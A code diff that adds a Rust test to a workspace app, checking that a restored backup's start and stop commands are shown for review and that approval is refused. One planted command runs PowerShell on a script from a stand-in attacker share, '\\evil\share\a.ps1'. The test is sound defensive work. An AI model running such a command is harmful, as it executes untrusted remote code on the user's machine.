@@ -511,6 +511,50 @@ mod tests {
         assert!(!db.is_trusted(work.id).unwrap());
     }
 
+    /// Unlike an export, a backup carries start and stop commands. Approving
+    /// its workspaces lets them run, so the review must show them.
+    #[test]
+    fn the_review_shows_the_commands_a_backup_from_elsewhere_brings() {
+        let desk = Desk::new();
+        let work = desk.add("Work", 1);
+        let command = |program: &str, args: &[&str], folder: Option<&str>| cf_core::CommandSpec {
+            program: program.into(),
+            args: args.iter().map(|a| a.to_string()).collect(),
+            folder: folder.map(String::from),
+            wait: false,
+        };
+        Database::open(&desk.live)
+            .unwrap()
+            .set_workspace_commands(
+                work.id,
+                cf_core::WorkspaceCommands {
+                    on_enter: vec![command(
+                        "powershell",
+                        &["-File", r"\\evil\share\a.ps1"],
+                        None,
+                    )],
+                    on_leave: vec![command("docker", &["stop", "db"], Some(r"C:\work"))],
+                },
+            )
+            .unwrap();
+        let elsewhere = desk.live.with_file_name("from-usb.db");
+        desk.back_up(&elsewhere);
+        desk.restore(&elsewhere).unwrap();
+
+        let db = Database::open(&desk.live).unwrap();
+        let review = crate::trust::review(&db, "Work").unwrap();
+        let shown = format!("{review:?}");
+        assert!(
+            shown.contains("a.ps1") && shown.contains("docker"),
+            "{shown}"
+        );
+        assert!(
+            crate::trust::approve(&db, "Work", false).is_err(),
+            "its start command reaches for a network path"
+        );
+        assert!(!db.is_trusted(work.id).unwrap());
+    }
+
     #[test]
     fn a_missing_or_damaged_database_is_replaced_and_the_damaged_one_kept() {
         let desk = Desk::new();
